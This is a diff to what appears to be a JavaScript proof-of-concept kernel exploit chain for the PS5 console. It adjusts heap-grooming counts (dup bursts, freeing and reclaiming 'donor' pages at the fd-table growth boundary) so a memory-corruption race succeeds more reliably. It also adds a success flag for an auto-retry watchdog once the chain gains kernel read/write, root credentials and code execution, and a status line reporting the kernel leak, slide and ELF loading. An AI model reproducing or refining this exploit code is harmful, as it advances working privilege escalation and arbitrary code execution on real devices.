@@ -31,6 +31,17 @@ const P749_PAT = 0x4141414141414141n;
 const P749_PRE_TOTAL = 4000;
 const P749_POST_TOTAL = 4220;
 const P749_TOTAL_DUPS = P749_PRE_TOTAL + P749_POST_TOTAL; // 8220
+// Donor-freshness (ported from probe757 a139b4f): the forged donors are freed by the
+// trunc0/trunc2 (shm->0) that sits between the d9a and d9b dup bursts in R9. Enlarging
+// d9a (82->660) pushes that free to just BEFORE the 5120->10240 fdgrowtable boundary, so
+// fd-table growth reclaims FRESH donor pages (p24->0-6) and ready=1 converts to a hit
+// instead of slot=-1. Net-zero: d9a+d9b stays 680, so lastDup/closeEnabled are unchanged.
+// DEFAULT OFF: d9a=82 is MotoSquid's proven-at-14 value (the 407-run era); the 660/20
+// split was a firstDup=17 stale-donor-race fix and that race doesn't occur at 14, so it
+// only adds variance here. Opt in to A/B it with window.P749_DONOR_FRESH = true.
+const P749_DONOR_FRESH = (typeof globalThis !== 'undefined' && globalThis.P749_DONOR_FRESH === true);
+const P749_D9A = P749_DONOR_FRESH ? 660 : 82;
+const P749_D9B = P749_DONOR_FRESH ? 20 : 598;
 const P749_CLOSE_PER_ROUND = 690;
 const P749_FAKE_FLAGS = 0x1234567b;
 const P749_MAGIC = 0x1122334455667788n;
@@ -686,14 +697,14 @@ function poc_run() {
   if (R === 9) {
     if (q.stop) return [p749E()];
     const calls = [];
-    calls.push({ raw: p749DupRaw(t, q.zeroFd, 82), tag: 'd9a' });
+    calls.push({ raw: p749DupRaw(t, q.zeroFd, P749_D9A), tag: 'd9a' });
     calls.push(p749S(74, [P749_P, P749_VPLEN, P749_PROT_R | P749_PROT_W | P749_PROT_GPU_R], 'mprotectCOW'));
     calls.push(p749S(74, [P749_P, P749_VPLEN, P749_PROT_R | P749_PROT_W | P749_PROT_GPU_R | P749_PROT_GPU_W], 'mprotectGPUW'));
     calls.push(p749S(480, [q.shmFd, 0], 'trunc0'));
     calls.push(p749S(74, [P749_P2, P749_VPLEN, P749_PROT_R | P749_PROT_W | P749_PROT_GPU_R], 'mprotectCOW2'));
     calls.push(p749S(74, [P749_P2, P749_VPLEN, P749_PROT_R | P749_PROT_W | P749_PROT_GPU_R | P749_PROT_GPU_W], 'mprotectGPUW2'));
     calls.push(p749S(480, [q.shm2Fd, 0], 'trunc2'));
-    calls.push({ raw: p749DupRaw(t, q.zeroFd, 598), tag: 'd9b' });
+    calls.push({ raw: p749DupRaw(t, q.zeroFd, P749_D9B), tag: 'd9b' });
     calls.push(p749E());
     q.ridx = {}; calls.forEach((c, i) => { if (c.tag) q.ridx[c.tag] = i + 1; });
     return calls;
@@ -2326,6 +2337,10 @@ function poc_done() {
       if (q.cleanupN > 0) q.cleanupCur = q.cleanupStartUsed + q.cleanupN;
       const err = p749ReadErrno(v, q);
       if (R === P749_ROUNDS - 1) {
+        // Standard success flag (parity with probe757) so the main.js auto-retry
+        // watchdog knows to stop reloading once the chain + code-exec landed.
+        globalThis.PS5_PROBE_SUCCESS = !!(q.exploitReady && q.verifyOk && q.dbgRootFinal && q.jxOk);
+        globalThis.PS5_PROBE_KIND = 'P749';
         p749Sync('P749$', `leak=${q.leak}|slide=0x${q.slide.toString(16)}|ready=${q.exploitReady ? 1 : 0}|hit=${q.hitFd}|rootOk=${q.rootOk ? 1 : 0}|pid=${q.pid}|dmap=0x${q.dmapBase.toString(16)}|alias=0x${q.dmapAlias.toString(16)}|pageOk=${q.pageOk ? 1 : 0}|aliasOk=${q.aliasOk ? 1 : 0}|verifyOk=${q.verifyOk ? 1 : 0}|rootFinal=${q.dbgRootFinal ? 1 : 0}|cleanup=${q.cleanupCur}|rangeEnd=${q.cleanupEnd}|testOk=${q.testOk ? 1 : 0}|copyOk=${q.pageCopyOk ? 1 : 0}|gpuDirect=${q.gpuDirectOk ? 1 : 0}|liveCred=0x${q.liveCred.toString(16)}|jitBits=${q.jitBitsOk ? 1 : 0}|jxOk=${q.jxOk ? 1 : 0}|elfOk=${q.elfOk ? 1 : 0}|elfSrc=${q.elfSrc}|elfErr=${q.elfErr}|elfLoads=${q.elfLoads}|elfRela=${q.elfRela}|elfSym=${q.elfSym}|elfUnres=${q.elfUnresolved}|chunksOk=${q.jxChunksOk}|imageOk=${q.jxImageOk ? 1 : 0}|rxWr=${q.rxWr}|bssEndOk=${q.bssEndOk ? 1 : 0}|stubOk=${q.stubOk ? 1 : 0}|dlOk=${q.dlOk ? 1 : 0}|dlOut=0x${q.dlOut.toString(16)}|entryOut=${q.entryOut}|entryOk=${q.jxEntryOk ? 1 : 0}|kpM=${q.kpMaster}|kpV=${q.kpVictim}|kpP=${q.kpPipe0},${q.kpPipe1}|kpipe=0x${q.kpPipeFile.toString(16)}|kdata=0x${q.kpKdata.toString(16)}|jxOff=0x${q.jxOff.toString(16)}|res=${q.resMode}|resOk=${q.resOk ? 1 : 0}|resCnt=${q.resCount}|jxRet=0x${q.jxRet.toString(16)}|jxRetOk=${q.jxRetOk ? 1 : 0}|jxPidOk=${q.jxPidOk ? 1 : 0}|jxNotifyOk=${q.jxNotifyOk ? 1 : 0}|jxSumOk=${q.jxSumOk ? 1 : 0}|jxRelocOk=${q.jxRelocOk ? 1 : 0}|jxMallocOk=${q.jxMallocOk ? 1 : 0}|jxStrlenOk=${q.jxStrlenOk ? 1 : 0}|jxMem=0x${q.jxMem.toString(16)}|phase=${q.phase}|err=${err}`);
         return true;
       }
